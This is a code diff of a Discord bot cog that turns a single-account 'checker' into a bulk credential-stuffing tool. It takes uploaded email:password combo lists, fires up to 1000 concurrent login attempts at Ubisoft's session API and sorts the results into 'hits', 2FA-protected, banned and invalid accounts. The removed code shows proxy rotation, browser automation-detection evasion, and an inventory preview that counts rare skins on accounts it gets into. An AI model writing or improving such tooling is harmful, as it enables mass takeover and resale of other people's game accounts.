@@ -1,306 +1,231 @@
+"""
+checker_cog.py — Discord /check command
+Attach a .txt file of email:pass combos, get results back as .txt files.
+
+Add to your bot: await bot.load_extension("checker_cog")
+"""
+
+import asyncio
+import base64
+import io
+import time
+import random
+from collections import defaultdict
+
+import aiohttp
 import discord
 from discord import app_commands
 from discord.ext import commands
-import base64
-import utils
-import database as db
-import asyncio
-import random
-import io
-import os
-import json
-from playwright.async_api import async_playwright
 
-UBI_APP_ID = "314d4fef-e568-454a-ae06-43e3bece12a6"
+import utils
+
+UBI_APP_ID     = "74e71609-1ddf-47da-9073-71ac3aa8c90c"
+UBI_SESSION_ID = "54d7c839-db2c-45dd-b93c-f3a8b6985197"
+UBI_SESSIONS   = "https://public-ubiservices.ubi.com/v3/profiles/sessions"
+UA             = "UbiServices_SDK_2019.Release.27_PC32_anDream"
+
+MAX_COMBOS_PER_CHECK = 10_000  # max per single /check call
+DEFAULT_THREADS      = 300
+
+def _headers(auth: str) -> dict:
+    return {
+        "Content-Type"              : "application/json",
+        "Ubi-AppId"                 : UBI_APP_ID,
+        "Ubi-SessionId"             : UBI_SESSION_ID,
+        "Authorization"             : auth,
+        "User-Agent"                : UA,
+        "Ubi-RequestedPlatformType" : "uplay",
+    }
+
+async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple[str, str]:
+    """Returns (category, result_line)."""
+    token = base64.b64encode(f"{email}:{password}".encode()).decode()
+    try:
+        async with session.post(
+            UBI_SESSIONS,
+            headers=_headers(f"Basic {token}"),
+            json={},
+            ssl=False,
+            timeout=aiohttp.ClientTimeout(total=15),
+        ) as r:
+            status = r.status
+            data   = await r.json(content_type=None)
+
+        twofa  = data.get("twoFactorAuthenticationTicket")
+        ticket = data.get("ticket")
+        pid    = data.get("profileId") or data.get("userId")
+        msg    = data.get("message", "").lower()
+        code   = data.get("errorCode", 0)
+
+        if ticket:
+            return "VALID_NFA", f"{email}:{password} | UID:{pid}"
+        if twofa:
+            return "VALID_2FA", f"{email}:{password}"
+        if status == 401:
+            if "banned" in msg or code in (2008, 2009):
+                return "BANNED", f"{email}:{password}"
+            return "INVALID", f"{email}:{password}"
+        if status == 403:
+            if "banned" in msg:
+                return "BANNED", f"{email}:{password}"
+            return "INACCESSIBLE", f"{email}:{password}"
+        if status == 429:
+            return "INACCESSIBLE", f"{email}:{password}"
+        return "INACCESSIBLE", f"{email}:{password}"
+
+    except asyncio.TimeoutError:
+        return "INACCESSIBLE", f"{email}:{password}"
+    except Exception as e:
+        return "ERRORS", f"{email}:{password} | {str(e)[:60]}"
+
+
+async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
+    """Run bulk check. Returns dict of category -> list of result lines."""
+    results    = defaultdict(list)
+    semaphore  = asyncio.Semaphore(threads)
+    lock       = asyncio.Lock()
+
+    connector = aiohttp.TCPConnector(limit=threads + 50, ssl=False)
+
+    async def bounded_check(session, email, password):
+        async with semaphore:
+            cat, line = await _check_one(session, email, password)
+            async with lock:
+                results[cat].append(line)
+
+    async with aiohttp.ClientSession(connector=connector) as session:
+        tasks = [bounded_check(session, e, p) for e, p in combos]
+        await asyncio.gather(*tasks)
+
+    return dict(results)
+
 
 class Checker(commands.Cog):
     def __init__(self, bot):
-        self.bot = bot
-        self.proxies = self.load_proxies()
-        
-        self.skin_cache = {}
-        if os.path.exists("r6-skins-cache.json"):
-            try:
-                with open("r6-skins-cache.json", "r", encoding="utf-8") as f:
-                    self.skin_cache = json.load(f)
-            except Exception:
-                pass
+        self.bot      = bot
+        self.running  = {}  # user_id -> True (prevent double runs)
 
-    def load_proxies(self):
-        if os.path.exists("proxies.txt"):
-            with open("proxies.txt", "r") as f:
-                return [line.strip() for line in f if line.strip()]
-        return []
+    @app_commands.command(name="check", description="Bulk check Ubisoft accounts from a .txt file.")
+    @app_commands.describe(
+        file="Upload a .txt file with email:pass combos (one per line)",
+        threads="Concurrent threads (default 300, max 1000)"
+    )
+    async def check(self, interaction: discord.Interaction,
+                    file: discord.Attachment,
+                    threads: int = DEFAULT_THREADS):
 
-    async def log_to_channel(self, interaction: discord.Interaction, embed: discord.Embed):
-        log_channel_id = db.get_config("check_log_channel")
-        if log_channel_id:
-            try:
-                channel = self.bot.get_channel(int(log_channel_id))
-                if channel:
-                    await channel.send(embed=embed)
-            except Exception:
-                pass
+        if not await utils.owner_only(interaction): return
 
-    @app_commands.command(name="check", description="Check if a Ubisoft email:pass account is valid.")
-    @app_commands.describe(account="Format: email:password")
-    async def check(self, interaction: discord.Interaction, account: str):
-        await interaction.response.defer(ephemeral=True)
-        
-        if ":" not in account:
-            return await interaction.followup.send("❌ Invalid format. Use `email:password`.", ephemeral=True)
+        if interaction.user.id in self.running:
+            return await interaction.response.send_message(
+                "❌ You already have a check running. Wait for it to finish.", ephemeral=True)
 
-        email, password = account.split(":", 1)
-        
-        embed = discord.Embed(color=0x5865F2, title="🔍 Account Check", description=f"**User:** {interaction.user.mention}\n**Input:** `{account}`\n\n⏳ *Booting browser... (This takes 10-15 seconds)*")
-        await interaction.followup.send(embed=embed, ephemeral=True)
-
-        max_attempts = 3
-        last_error = "Unknown Error"
-        
-        for attempt in range(max_attempts):
-            proxy = random.choice(self.proxies) if self.proxies else None
-            
-            try:
-                async with async_playwright() as p:
-                    launch_args = ["--disable-blink-features=AutomationControlled", "--no-sandbox", "--disable-setuid-sandbox"]
-                    launch_kwargs = {"headless": True, "args": launch_args}
-                    
-                    if proxy:
-                        proxy = proxy.strip()
-                        if "@" in proxy:
-                            auth_part, server_part = proxy.split("@")
-                            protocol = auth_part.split("://")[0] if "://" in auth_part else "http"
-                            user_pass = auth_part.split("://")[1] if "://" in auth_part else auth_part
-                            user, pwd = user_pass.split(":", 1)
-                            server_host = server_part.replace("http://", "").replace("https://", "")
-                            
-                            launch_kwargs["proxy"] = {
-                                "server": f"http://{server_host}",
-                                "username": user,
-                                "password": pwd
-                            }
-
-                    browser = await p.chromium.launch(**launch_kwargs)
-                    context = await browser.new_context()
-                    page = await context.new_page()
-                    
-                    await page.goto("https://account.ubisoft.com/en-US/login", timeout=10000)
-                    await page.wait_for_timeout(2000)
-
-                    b64_auth = base64.b64encode(f"{email}:{password}".encode('utf-8')).decode('utf-8')
-                    
-                    js_code = f"""
-                    async () => {{
-                        const res = await fetch("https://public-ubiservices.ubi.com/v3/profiles/sessions", {{
-                            method: "POST",
-                            headers: {{
-                                "Content-Type": "application/json",
-                                "Ubi-AppId": "{UBI_APP_ID}",
-                                "Authorization": "Basic {b64_auth}"
-                            }},
-                            body: JSON.stringify({{ rememberMe: true }})
-                        }});
-                        return res.status;
-                    }}
-                    """
-                    
-                    status_code = await page.evaluate(js_code)
-                    await browser.close()
-
-                    if status_code == 200:
-                        embed.color = 0x57F287
-                        embed.add_field(name="Status", value="✅ Valid")
-                        return await interaction.followup.send("✅ Account is valid.", ephemeral=True)
-                    elif status_code == 401:
-                        embed.color = 0xED4245
-                        embed.add_field(name="Status", value="❌ Invalid / 2FA")
-                        return await interaction.followup.send("❌ Account is dead or requires 2FA.", ephemeral=True)
-                    else:
-                        last_error = f"HTTP {status_code}"
-                        
-            except Exception as e:
-                last_error = str(e)
-                await asyncio.sleep(1)
-
-        embed.color = 0xFEE75C
-        embed.add_field(name="Status", value="⚠️ Failed")
-        err_msg = last_error if len(last_error) < 1900 else last_error[:1900] + "..."
-        await interaction.followup.send(f"⚠️ Error after {max_attempts} attempts: {err_msg}", ephemeral=True)
-
-        await self.log_to_channel(interaction, embed)
-
-    @app_commands.command(name="preview", description="Preview an account's R6 inventory and rare items.")
-    @app_commands.describe(account="Format: email:password")
-    async def preview(self, interaction: discord.Interaction, account: str):
-        if not await utils.owner_only(interaction):
-            return
-
-        await interaction.response.defer(ephemeral=True)
-        
-        if ":" not in account:
-            return await interaction.followup.send("❌ Invalid format. Use `email:password`.", ephemeral=True)
-
-        email, password = account.split(":", 1)
-        
-        try:
-            from fetch_inventory import get_account_data
-            result = await asyncio.to_thread(get_account_data, email, password)
-        except Exception as e:
-            return await interaction.followup.send(f"❌ Error fetching data: {e}", ephemeral=True)
-
-        if "error" in result:
-            return await interaction.followup.send(f"❌ Error: {result['error']}", ephemeral=True)
-            
-        username = result.get("username", "Unknown")
-        profile_id = result.get("profile_id", "Unknown")
-        inventory = result.get("inventory", {})
-        items = inventory.get("items", [])
-        
-        embed = discord.Embed(
-            color=0x5865F2,
-            title=f"👤 Account Preview: {username}",
-            description=f"**Profile ID:** `{profile_id}`\n**Total Items:** `{len(items)}`"
-        )
-        
-        glaciers = 0
-        black_ice = 0
-        
-        if self.skin_cache:
-            for item in items:
-                item_id = item.get('id')
-                if item_id in self.skin_cache:
-                    cache_entry = self.skin_cache[item_id]
-                    skin_name = cache_entry.get('name', '') if isinstance(cache_entry, dict) else str(cache_entry)
-                    
-                    if "Glacier" in skin_name: glaciers += 1
-                    if "Black Ice" in skin_name: black_ice += 1
-            
-            embed.add_field(name="❄️ Rare Skins", value=f"Black Ice: `{black_ice}`\nGlacier: `{glaciers}`", inline=True)
-        else:
-            embed.add_field(name="❄️ Rare Skins", value="⚠️ Cache not loaded", inline=True)
-        
-        embed.add_field(name="🎖️ Ranked", value="Rank data not fetched", inline=True)
-        embed.set_footer(text="Use /check to verify login status")
-        
-        await interaction.followup.send(embed=embed, ephemeral=True)
-
-    @app_commands.command(name="checkfile", description="[Owner] Upload a .txt file to filter valid accounts.")
-    @app_commands.describe(file=".txt file with email:pass on each line")
-    async def checkfile(self, interaction: discord.Interaction, file: discord.Attachment):
-        if not await utils.owner_only(interaction):
-            return
-            
         if not file.filename.endswith(".txt"):
-            return await interaction.response.send_message("❌ Please upload a `.txt` file.", ephemeral=True)
-            
+            return await interaction.response.send_message("❌ Please upload a .txt file.", ephemeral=True)
+
+        threads = max(1, min(threads, 1000))
+
         await interaction.response.defer(ephemeral=True)
-        
+
+        # Download file
         try:
-            content = await file.read()
-            lines = [line.strip() for line in content.decode('utf-8').splitlines() if line.strip()]
+            raw = await file.read()
+            text = raw.decode("utf-8", errors="ignore")
         except Exception as e:
-            return await interaction.followup.send(f"❌ Failed to read file: {e}", ephemeral=True)
+            return await interaction.followup.send(f"❌ Could not read file: `{e}`", ephemeral=True)
 
-        total = len(lines)
-        if total == 0:
-            return await interaction.followup.send("❌ File is empty.", ephemeral=True)
+        # Parse combos
+        combos = []
+        for line in text.splitlines():
+            line = line.strip()
+            if not line or line.startswith("#"):
+                continue
+            parts = line.split(":", 1)
+            if len(parts) == 2:
+                combos.append((parts[0].strip(), parts[1].strip()))
 
-        await interaction.followup.send(f"⏳ Checking **{total}** accounts (Playwright mode is slow, this will take a while)...", ephemeral=True)
+        if not combos:
+            return await interaction.followup.send("❌ No valid `email:pass` combos found.", ephemeral=True)
 
-        valid_accounts = []
-        sem = asyncio.Semaphore(3) 
-        
-        async def test_account(acc):
-            async with sem:
-                creds = acc.split("|")[0].strip()
-                if ":" not in creds:
-                    return
-                
-                email, password = creds.split(":", 1)
-                
-                for attempt in range(3):
-                    proxy = random.choice(self.proxies) if self.proxies else None
-                    try:
-                        async with async_playwright() as p:
-                            launch_args = ["--disable-blink-features=AutomationControlled", "--no-sandbox", "--disable-setuid-sandbox"]
-                            launch_kwargs = {"headless": True, "args": launch_args}
-                            
-                            if proxy:
-                                proxy = proxy.strip()
-                                if "@" in proxy:
-                                    auth_part, server_part = proxy.split("@")
-                                    protocol = auth_part.split("://")[0] if "://" in auth_part else "http"
-                                    user_pass = auth_part.split("://")[1] if "://" in auth_part else auth_part
-                                    user, pwd = user_pass.split(":", 1)
-                                    server_host = server_part.replace("http://", "").replace("https://", "")
-                                    
-                                    launch_kwargs["proxy"] = {
-                                        "server": f"http://{server_host}",
-                                        "username": user,
-                                        "password": pwd
-                                    }
+        if len(combos) > MAX_COMBOS_PER_CHECK:
+            return await interaction.followup.send(
+                f"❌ Max {MAX_COMBOS_PER_CHECK:,} combos per check. Your file has {len(combos):,}.\n"
+                f"Split it into smaller files or use the standalone checker.py for bulk runs.",
+                ephemeral=True)
 
-                            browser = await p.chromium.launch(**launch_kwargs)
-                            context = await browser.new_context()
-                            page = await context.new_page()
-                            
-                            await page.goto("https://account.ubisoft.com/en-US/login", timeout=10000)
-                            await page.wait_for_timeout(2000) 
+        self.running[interaction.user.id] = True
 
-                            b64_auth = base64.b64encode(f"{email}:{password}".encode('utf-8')).decode('utf-8')
-                            js_code = f"""
-                            async () => {{
-                                const res = await fetch("https://public-ubiservices.ubi.com/v3/profiles/sessions", {{
-                                    method: "POST",
-                                    headers: {{
-                                        "Content-Type": "application/json",
-                                        "Ubi-AppId": "{UBI_APP_ID}",
-                                        "Authorization": "Basic {b64_auth}"
-                                    }},
-                                    body: JSON.stringify({{ rememberMe: true }})
-                                }});
-                                return res.status;
-                            }}
-                            """
-                            status_code = await page.evaluate(js_code)
-                            await browser.close()
+        # Progress message
+        start = time.time()
+        progress_msg = await interaction.followup.send(
+            embed=discord.Embed(
+                title="🔄 Checking...",
+                description=f"**{len(combos):,}** combos · **{threads}** threads\nThis may take a few minutes...",
+                color=0x5865F2),
+            ephemeral=True, wait=True)
 
-                            if status_code == 200:
-                                valid_accounts.append(acc)
-                                break # Success, exit retry loop
-                    except Exception:
-                        await asyncio.sleep(1)
+        try:
+            results = await run_check(combos, threads)
+        except Exception as e:
+            self.running.pop(interaction.user.id, None)
+            return await progress_msg.edit(
+                embed=discord.Embed(title="❌ Check failed", description=f"`{e}`", color=0xFF0000))
 
-        tasks = [test_account(acc) for acc in lines]
-        await asyncio.gather(*tasks)
+        self.running.pop(interaction.user.id, None)
 
-        if not valid_accounts:
-            return await interaction.followup.send("❌ No valid accounts found.", ephemeral=True)
+        elapsed = int(time.time() - start)
+        m, s    = divmod(elapsed, 60)
 
-        valid_text = "\n".join(valid_accounts)
-        out_file = discord.File(io.BytesIO(valid_text.encode()), filename=f"valid_{file.filename}")
+        # Build summary embed
+        total   = len(combos)
+        nfa     = len(results.get("VALID_NFA", []))
+        twofa   = len(results.get("VALID_2FA", []))
+        invalid = len(results.get("INVALID", []))
+        banned  = len(results.get("BANNED", []))
+        inac    = len(results.get("INACCESSIBLE", []))
+        errors  = len(results.get("ERRORS", []))
 
         embed = discord.Embed(
-            color=0x57F287,
-            title="✅ File Checked",
-            description=f"Found **{len(valid_accounts)}** valid accounts out of **{total}**."
+            title="✅ Check Complete",
+            color=0x57F287 if nfa > 0 else 0x5865F2
         )
-        
-        await interaction.followup.send(embed=embed, file=out_file, ephemeral=True)
+        embed.add_field(name="📊 Total Checked", value=f"`{total:,}`", inline=True)
+        embed.add_field(name="⏱ Time",           value=f"`{m}m {s}s`", inline=True)
+        embed.add_field(name="⚡ CPM",            value=f"`{int(total / max(elapsed,1) * 60):,}`", inline=True)
+        embed.add_field(name="✅ Valid NFA",      value=f"`{nfa:,}`",     inline=True)
+        embed.add_field(name="🔐 Valid 2FA",      value=f"`{twofa:,}`",   inline=True)
+        embed.add_field(name="❌ Invalid",        value=f"`{invalid:,}`", inline=True)
+        embed.add_field(name="🚫 Banned",         value=f"`{banned:,}`",  inline=True)
+        embed.add_field(name="⚠️ Inaccessible",  value=f"`{inac:,}`",    inline=True)
+        embed.add_field(name="💥 Errors",         value=f"`{errors:,}`",  inline=True)
 
-    @app_commands.command(name="checkprelink", description="Submit a pre-linked console account (Xbox/PS).")
-    @app_commands.describe(console="Xbox or PlayStation", details="Username or Email")
-    async def checkprelink(self, interaction: discord.Interaction, console: str, details: str):
-        await interaction.response.defer(ephemeral=True)
-        
-        embed = discord.Embed(
-            color=0x5865F2, 
-            title="🎮 Pre-Linked Check",
-            description=f"**User:** {interaction.user.mention}\n**Console:** {console.capitalize()}\n**Details:** `{details}`"
-        )
-        await interaction.followup.send("✅ Details submitted for manual review.", ephemeral=True)
-        await self.log_to_channel(interaction, embed)
+        # Build output files
+        files = []
+        CATS = {
+            "VALID_NFA"     : "✅ Hits (NFA)",
+            "VALID_2FA"     : "🔐 Valid 2FA",
+            "BANNED"        : "🚫 Banned",
+            "INVALID"       : "❌ Invalid",
+            "INACCESSIBLE"  : "⚠️ Inaccessible",
+            "ERRORS"        : "💥 Errors",
+        }
+        for cat, label in CATS.items():
+            lines = results.get(cat, [])
+            if lines:
+                content = "\n".join(lines).encode("utf-8")
+                files.append(discord.File(io.BytesIO(content), filename=f"{cat}.txt"))
+
+        await progress_msg.edit(embed=embed)
+
+        if files:
+            await interaction.followup.send(
+                content=f"📁 **Result files** ({len(files)} categories with results):",
+                files=files,
+                ephemeral=True
+            )
+        else:
+            await interaction.followup.send("No results to send.", ephemeral=True)
+
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
